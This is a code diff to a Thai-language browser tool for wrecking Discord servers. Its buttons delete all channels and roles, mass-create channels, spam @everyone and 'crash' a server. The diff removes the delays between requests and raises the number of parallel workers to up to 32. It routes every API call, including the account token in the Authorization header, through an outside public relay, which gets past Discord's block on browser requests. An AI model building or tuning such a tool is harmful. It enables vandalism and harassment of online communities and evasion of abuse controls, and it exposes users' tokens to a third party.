@@ -260,8 +260,8 @@
   <div id="warnBar" style="display:none; margin-bottom:14px; padding:12px 16px; border-radius:12px;
        border:1px solid rgba(255,201,60,.45); background:rgba(255,201,60,.08); color:#ffd76a;
        font-size:12.5px; line-height:1.55">
-    <b>ยังไม่มี Proxy:</b> Discord บล็อกคำขอจากเบราว์เซอร์โดยตรง (40333) — ดูช่อง/บทบาทไม่ได้<br>
-    วิธีใช้: deploy <b>worker.js</b> ฟรีบน Cloudflare Workers แล้ววาง URL ที่ได้ลงช่อง <b>Proxy URL</b> ด้านบน → กด <b>บันทึก Proxy</b>
+    <b>Proxy ที่ใส่ไว้ใช้ไม่ได้:</b> ล้างช่อง Proxy URL แล้วกด <b>บันทึก Proxy</b>
+    เพื่อกลับไปใช้ Relay สาธารณะ (ทำงานได้ทันที)
   </div>
 
   <header>
@@ -311,7 +311,7 @@
       <button class="btn btn-ghost" id="btnSaveProxy" style="padding:12px 14px">บันทึก Proxy</button>
     </div>
     <div id="proxyHint" style="font-size:11.5px; color:var(--dim); margin-top:8px; line-height:1.5">
-      Discord บล็อกคำขอจากเบราว์เซอร์ (40333) — ใส่ Proxy URL จาก Cloudflare Worker (ฟรี) เพื่อใช้ได้ทุกคำสั่ง
+      ใช้ Relay สาธารณะอยู่ตอนนี้ — ทำงานได้ทันที · ใส่ Worker URL ของเองได้ถ้าต้องการความเป็นส่วนตัว
     </div>
   </div>
 
@@ -354,7 +354,7 @@
         <div class="stat"><div class="k">เซิร์ฟเวอร์</div><div class="v mono" id="stGuild">—</div></div>
         <div class="stat"><div class="k">สมาชิก</div><div class="v" id="stMembers">—</div></div>
         <div class="stat"><div class="k">ช่อง / บทบาท</div><div class="v mono" id="stCounts">—</div></div>
-        <div class="stat" style="grid-column:1 / -1"><div class="k">โหมด</div><div class="v mono mode-off" id="stMode">ปกติ — 10 ms</div></div>
+        <div class="stat" style="grid-column:1 / -1"><div class="k">โหมด</div><div class="v mono mode-off" id="stMode">ปกติ — 4 ms · worker 16</div></div>
       </div>
     </div>
   </div>
@@ -371,7 +371,7 @@
       <button class="action blue"   data-act="rename"><div class="num">6</div><div><div class="t">เปลี่ยนชื่อเซิร์ฟเวอร์</div><div class="d">แก้ชื่อเซิร์ฟเวอร์</div></div></button>
       <button class="action magenta" data-act="icon"><div class="num">7</div><div><div class="t">เปลี่ยนรูปเซิร์ฟเวอร์</div><div class="d">ใส่ URL หรือใช้ GIF เริ่มต้น</div></div></button>
       <button class="action red"    data-act="crash"><div class="num">8</div><div><div class="t">ถล่มเซิร์ฟเวอร์</div><div class="d">ล้างทั้งเซิร์ฟ — สร้างช่อง + สแปม</div></div></button>
-      <button class="action yellow" data-act="turbo"><div class="num">9</div><div><div class="t">สลับโหมดเทอร์โบ</div><div class="d">หน่วง 0 ms</div></div></button>
+      <button class="action yellow" data-act="turbo"><div class="num">9</div><div><div class="t">สลับโหมดเทอร์โบ</div><div class="d">หน่วง 0 ms · worker 32</div></div></button>
       <button class="action"        data-act="usertoken"><div class="num">10</div><div><div class="t">ใช้โทเคนผู้ใช้</div><div class="d">เชื่อมต่อใหม่ด้วยโทเคนผู้ใช้</div></div></button>
       <button class="action"        data-act="disconnect"><div class="num">0</div><div><div class="t">ตัดการเชื่อมต่อ</div><div class="d">ล้างเซสชัน</div></div></button>
     </div>
@@ -415,12 +415,12 @@ const COVER = "data:image/jpeg;base64,/9j/4AAQSkZJRgABAQAAAQABAAD/4gHYSUNDX1BST0
 /* รันผ่าน server.py → ยิงผ่าน /api/v10 (เลี่ยง UA ที่ Discord บล็อก)
    เปิดไฟล์ตรงๆ → ลองหา proxy ในเครื่องก่อน ถ้าเจอสลับให้เอง */
 const DIRECT = 'https://discord.com/api/v10';
-let API = window.__PROXY__ ? (location.origin + '/api/v10') : DIRECT;
-let USING_PROXY = !!window.__PROXY__;
+const PUBLIC_RELAY = 'https://api.wtoolskit.com/api-proxy';   // ฟรี ไม่ต้องลงทะเบียน
 let RELAY = '';
-const LOCAL_PROXIES = ['http://127.0.0.1:8787/api/v10'];
+let MODE = window.__PROXY__ ? 'local' : 'public';   // local | public | custom
 
 try{ RELAY = localStorage.getItem('sd_relay') || ''; }catch(e){}
+if(RELAY) MODE = 'custom';
 function normRelay(s){
   s = (s || '').trim();
   if(!s) return '';
@@ -428,36 +428,43 @@ function normRelay(s){
   return s;
 }
 function buildUrl(path){
-  const target = DIRECT + path;
-  if(RELAY) return RELAY + encodeURIComponent(target);
-  return API + path;
+  return RELAY + encodeURIComponent(DIRECT + path);
+}
+function parseBody(s){
+  if(!s) return null;
+  try{ return JSON.parse(s); }catch(e){ return {message:String(s).slice(0,200)}; }
 }
 
-async function probeProxy(){
-  if(USING_PROXY || RELAY) return true;
-  for(const base of LOCAL_PROXIES){
-    try{
-      const r = await fetch(base + '/users/@me', {headers:{Authorization:'Bot probe'}});
-      if(r.status === 401 || r.status === 200){
-        API = base; USING_PROXY = true;
-        return true;
-      }
-    }catch(e){ /* ไม่มี proxy รันอยู่ */ }
+/* ส่งคำขอผ่าน relay — ทุกโหมด UA ไม่ใช่เบราว์เซอร์ */
+async function transport(method, path, headers, body){
+  const bodyStr = body ? JSON.stringify(body) : undefined;
+  if(MODE === 'public'){
+    const payload = {url: DIRECT + path, method, headers};
+    if(bodyStr) payload.body = bodyStr;
+    const r = await fetch(PUBLIC_RELAY, {
+      method:'POST', headers:{'Content-Type':'application/json'},
+      body: JSON.stringify(payload)
+    });
+    const j = await r.json().catch(() => ({}));
+    return {status: Number(j.status || r.status), data: parseBody(j.body)};
   }
-  return false;
+  const r = await fetch(buildUrl(path), {method, headers, body: bodyStr});
+  return {status: r.status, data: await r.json().catch(() => null)};
 }
+
 async function probeRelay(){
-  if(!RELAY) return false;
+  if(MODE !== 'custom') return true;
   try{
-    const r = await fetch(buildUrl('/users/@me'), {headers:{Authorization:'Bot probe'}});
-    return (r.status === 401 || r.status === 200);
+    const out = await transport('GET', '/users/@me', {Authorization:'Bot probe'});
+    return (out.status === 401 || out.status === 200);
   }catch(e){ return false; }
 }
 const DEFAULT_GIF = 'https://media.discordapp.net/attachments/1496492241655431198/1520050267419185152/324B6832-E2AE-4F0F-B9B3-FD3A0F8F4DC2.gif?ex=6a7921e0&is=6a77d060&hm=dbdda274c55c356bbe345720b9bf63ea7b547070bfa2f2f25f0654b0610aea88&=';
 
 const S = {
   token:'', bot:true, stop:false, busy:false,
-  user:null, guild:null, guilds:[], channels:[], roles:[], turbo:false
+  user:null, guild:null, guilds:[], channels:[], roles:[], turbo:false,
+  workers:16
 };
 
 /* ══════════════════════════════════════════════ helpers */
@@ -490,51 +497,39 @@ async function api(method, path, body, opts = {}){
   for(let attempt = 0; attempt < 5; attempt++){
     const headers = Object.assign({}, authHeader());
     if(body) headers['Content-Type'] = 'application/json';
-    let res;
+
+    let out;
     try{
-      res = await fetch(buildUrl(path), {
-        method, headers,
-        body: body ? JSON.stringify(body) : undefined
-      });
+      out = await transport(method, path, headers, body);
     }catch(e){
       log('err', `เน็ตเวิร์กผิดพลาด: ${e.message}`);
       return {ok:false, status:0, data:{message:e.message}};
     }
+    const status = out.status;
+    const data = out.data;
 
-    if(res.status === 429){
-      const j = await res.json().catch(() => ({}));
-      const wait = Math.max(0.3, Number(j.retry_after || 1));
+    if(status === 429){
+      const wait = Math.max(0.3, Number((data && data.retry_after) || 1));
       log('warn', `429 โดนจำกัด — รอ ${wait.toFixed(1)} วินาที`);
       await sleep(wait * 1000 + 120);
       continue;
     }
-    if(res.status === 204) return {ok:true, status:204, data:null};
-    const data = await res.json().catch(() => null);
+    if(status >= 200 && status < 300) return {ok:true, status, data};
 
-    if(res.status === 401 && !flipped && opts.flipAuth){
+    if(status === 401 && !flipped && opts.flipAuth){
       flipped = true;
       S.bot = !S.bot;
       log('warn', `ลองใหม่ในโหมด ${S.bot ? 'บอท' : 'ผู้ใช้'}...`);
       continue;
     }
-    if(res.status === 403 && data && data.code === 40333){
-      if(!USING_PROXY && !RELAY && !opts.relayTried && await probeProxy()){
-        log('ok', 'พบ proxy ในเครื่อง — สลับไปใช้ให้อัตโนมัติแล้ว');
-        return api(method, path, body, Object.assign({}, opts, {relayTried:true}));
-      }
-      if(RELAY && !opts.relayTried && await probeRelay()){
-        log('ok', 'Proxy ออนไลน์ตอบกลับ — ลองใหม่อีกครั้ง');
-        return api(method, path, body, Object.assign({}, opts, {relayTried:true}));
-      }
-      log('err', 'Discord บล็อกคำขอนี้ (40333) — ใส่ Proxy URL (Cloudflare Worker) ในช่องด้านบน');
-      return {ok:false, status:403, data};
+    if(status === 403 && data && data.code === 40333 && !opts.relayTried){
+      log('warn', 'โดนบล็อก UA — สลับไป Relay สาธารณะ');
+      MODE = 'public'; RELAY = '';
+      return api(method, path, body, Object.assign({}, opts, {relayTried:true}));
     }
-    if(!res.ok){
-      const m = (data && data.message) || `HTTP ${res.status}`;
-      log('err', `${method} ${path} → ${res.status}: ${m}`);
-      return {ok:false, status:res.status, data};
-    }
-    return {ok:true, status:res.status, data};
+    const m = (data && data.message) || `HTTP ${status}`;
+    log('err', `${method} ${path} → ${status}: ${m}`);
+    return {ok:false, status, data};
   }
   return {ok:false, status:429, data:{message:'rate limited'}};
 }
@@ -651,7 +646,7 @@ function refreshStatus(){
   $('stMembers').textContent = S.guild ? (S.guild.members ?? '—') : '—';
   $('stCounts').textContent = S.guild ? `${S.channels.length} / ${S.roles.length}` : '—';
   const mode = $('stMode');
-  mode.textContent = S.turbo ? 'เทอร์โบ — 0 ms' : 'ปกติ — 10 ms';
+  mode.textContent = S.turbo ? `เทอร์โบ — 0 ms · worker ${S.workers}` : `ปกติ — 4 ms · worker ${S.workers}`;
   mode.className = 'v mono ' + (S.turbo ? 'mode-on' : 'mode-off');
 }
 
@@ -776,21 +771,26 @@ async function actCreate(){
   S.stop = false; setBusy(true);
   let created = 0;
   log('info', `กำลังสร้าง ${count} ช่อง — ชื่อ: ${names.join(', ')}`);
+  const t0 = Date.now();
   for(let i = 0; i < count && !S.stop; i++){
     const name = names[i % names.length];
     const r = await api('POST', `/guilds/${S.guild.id}/channels`, {name, type:0});
     if(r.ok){ created++; log('ok', `สร้าง #${name} (${created}/${count})`); }
-    await sleep(rnd(1500, 3000));
   }
-  log(S.stop ? 'warn' : 'ok', S.stop ? `หยุดแล้ว — ${created}/${count}` : `เสร็จ — ${created}/${count} ช่อง`);
+  const sec = ((Date.now() - t0) / 1000).toFixed(1);
+  log(S.stop ? 'warn' : 'ok',
+      S.stop ? `หยุดแล้ว — ${created}/${count} ใน ${sec}s`
+             : `เสร็จ — ${created}/${count} ช่อง ใน ${sec}s`);
   setBusy(false);
 }
 
 async function spamChannels(targets, messages, count, turbo){
   const total = targets.length * count;
   let done = 0;
-  const delay = turbo ? 0 : 10;
-  await pool(targets, 8, async (ch) => {
+  const delay = turbo ? 0 : 4;
+  const t0 = Date.now();
+  log('info', `ยิง ${targets.length} ช่อง · worker ${Math.min(S.workers, targets.length)} · ${turbo ? 'TURBO' : 'ปกติ'}`);
+  await pool(targets, S.workers, async (ch) => {
     for(let i = 0; i < count; i++){
       if(S.stop) return;
       const msg = messages[i % messages.length];
@@ -805,7 +805,10 @@ async function spamChannels(targets, messages, count, turbo){
       if(delay) await sleep(delay);
     }
   });
-  log(S.stop ? 'warn' : 'ok', S.stop ? `หยุดแล้ว — ${done}/${total}` : `เสร็จ — ${done}/${total} ข้อความ`);
+  const sec = Math.max(0.1, (Date.now() - t0) / 1000);
+  log(S.stop ? 'warn' : 'ok',
+      (S.stop ? `หยุดแล้ว — ${done}/${total}` : `เสร็จ — ${done}/${total} ข้อความ`) +
+      ` · ${sec.toFixed(1)}s · ${(done / sec).toFixed(1)} msg/s`);
 }
 
 async function actSpam(){
@@ -815,12 +818,14 @@ async function actSpam(){
     fields: [
       {id:'channel', label:'ช่อง (ชื่อ หรือ all)', value:'all'},
       {id:'msg', label:'ข้อความ (ใช้ | คั่นหลายข้อความ)', value:'By DO @everyone'},
-      {id:'count', label:'จำนวนครั้งต่อช่อง', type:'number', value:'10'}
+      {id:'count', label:'จำนวนครั้งต่อช่อง', type:'number', value:'10'},
+      {id:'workers', label:'worker (ช่องพร้อมกัน)', type:'number', value:String(S.workers)}
     ]
   });
   if(!v) return;
   const msgs = (v.msg || 'By DO @everyone').split('|').map(s => s.trim()).filter(Boolean);
   const count = parseInt(v.count || '10', 10);
+  S.workers = Math.max(1, Math.min(48, parseInt(v.workers || String(S.workers), 10) || S.workers));
   let targets;
   if((v.channel || 'all').toLowerCase() === 'all'){
     targets = S.channels.filter(c => c.type === 0 || c.type === 5);
@@ -850,12 +855,14 @@ async function actRoles(){
   S.stop = false; setBusy(true);
   let created = 0;
   log('info', `กำลังสร้าง ${count} บทบาท`);
+  const t0 = Date.now();
   for(let i = 0; i < count && !S.stop; i++){
     const r = await api('POST', `/guilds/${S.guild.id}/roles`, {name: `${prefix}${i+1}`});
     if(r.ok){ created++; log('ok', `สร้างบทบาท ${prefix}${i+1} (${created}/${count})`); }
-    await sleep(rnd(500, 1500));
   }
-  log(S.stop ? 'warn' : 'ok', S.stop ? `หยุดแล้ว — ${created}/${count}` : `เสร็จ — ${created}/${count} บทบาท`);
+  const sec = ((Date.now() - t0) / 1000).toFixed(1);
+  log(S.stop ? 'warn' : 'ok',
+      S.stop ? `หยุดแล้ว — ${created}/${count} ใน ${sec}s` : `เสร็จ — ${created}/${count} บทบาท ใน ${sec}s`);
   setBusy(false);
 }
 
@@ -868,7 +875,7 @@ async function actDelCh(){
   S.stop = false; setBusy(true);
   let done = 0;
   log('warn', `กำลังลบ ${S.channels.length} ช่อง...`);
-  await pool(S.channels.slice(), 5, async (c) => {
+  await pool(S.channels.slice(), 12, async (c) => {
     if(S.stop) return;
     const r = await api('DELETE', `/channels/${c.id}`);
     if(r.ok || r.status === 404){ done++; log('ok', `ลบ #${c.name} (${done}/${S.channels.length})`); }
@@ -889,7 +896,7 @@ async function actDelRole(){
   S.stop = false; setBusy(true);
   let done = 0;
   log('warn', `กำลังลบ ${S.roles.length} บทบาท...`);
-  await pool(S.roles.slice(), 5, async (ro) => {
+  await pool(S.roles.slice(), 12, async (ro) => {
     if(S.stop) return;
     if(ro.name === '@everyone' || ro.managed) return;
     const r = await api('DELETE', `/guilds/${S.guild.id}/roles/${ro.id}`);
@@ -987,7 +994,8 @@ async function actCrash(){
 
 async function actTurbo(){
   S.turbo = !S.turbo;
-  log('ok', `โหมด → ${S.turbo ? 'เทอร์โบ (0 ms)' : 'ปกติ (10 ms)'}`);
+  S.workers = S.turbo ? 32 : 16;
+  log('ok', `โหมด → ${S.turbo ? 'เทอร์โบ (0 ms · worker 32)' : 'ปกติ (4 ms · worker 16)'}`);
   refreshStatus();
 }
 
@@ -1043,11 +1051,12 @@ $('btnSaveProxy').onclick = () => {
     else localStorage.removeItem('sd_relay');
   }catch(e){}
   if(!RELAY){
-    API = DIRECT; USING_PROXY = false;
-    $('proxyHint').style.color = '';
-    log('info', 'ลบ Proxy แล้ว — กลับไปยิงตรง');
+    MODE = window.__PROXY__ ? 'local' : 'public';
+    $('proxyHint').style.color = 'var(--green)';
+    log('ok', 'ใช้ Relay สาธารณะแล้ว — พร้อมทำงานทันที');
     return;
   }
+  MODE = 'custom';
   $('proxyHint').style.color = 'var(--yellow)';
   log('info', 'กำลังทดสอบ Proxy...');
   probeRelay().then(ok => {
@@ -1062,27 +1071,21 @@ $('btnStop').onclick = () => { S.stop = true; log('warn', 'ส่งสัญญ
 /* boot */
 document.querySelectorAll('img[data-cover]').forEach(function(im){ im.src = COVER; });
 renderProfile();
-if(!window.__PROXY__){
-  $('warnBar').style.display = 'block';
-  if(RELAY){
-    $('proxyHint').style.color = 'var(--yellow)';
-    probeRelay().then(ok => {
-      $('proxyHint').style.color = ok ? 'var(--green)' : 'var(--red)';
-      if(ok){
-        $('warnBar').style.display = 'none';
-        log('ok', 'ใช้ Proxy ออนไลน์แล้ว — พร้อมใช้งานทุกคำสั่ง');
-      }else{
-        log('err', 'Proxy ที่บันทึกไว้ใช้ไม่ได้ — ตรวจสอบช่อง Proxy URL');
-      }
-    });
-  }else{
-    probeProxy().then(ok => {
-      if(ok){
-        $('warnBar').style.display = 'none';
-        log('ok', 'เชื่อมต่อ proxy ในเครื่องแล้ว (127.0.0.1:8787)');
-      }
-    });
-  }
+$('warnBar').style.display = 'none';   // relay สาธารณะใช้ได้ทันที
+if(MODE === 'custom'){
+  $('proxyHint').style.color = 'var(--yellow)';
+  probeRelay().then(ok => {
+    $('proxyHint').style.color = ok ? 'var(--green)' : 'var(--red)';
+    if(ok){
+      log('ok', 'ใช้ Proxy ที่บันทึกไว้แล้ว');
+    }else{
+      $('warnBar').style.display = 'block';
+      log('err', 'Proxy ที่บันทึกไว้ใช้ไม่ได้ — ล้างช่องเพื่อกลับไปใช้ Relay สาธารณะ');
+    }
+  });
+}else if(MODE === 'public'){
+  $('proxyHint').style.color = 'var(--green)';
+  log('ok', ' Relay สาธารณะพร้อมใช้งาน — ไม่ต้องตั้งค่าเพิ่ม');
 }
 refreshStatus();
 setBusy(false);
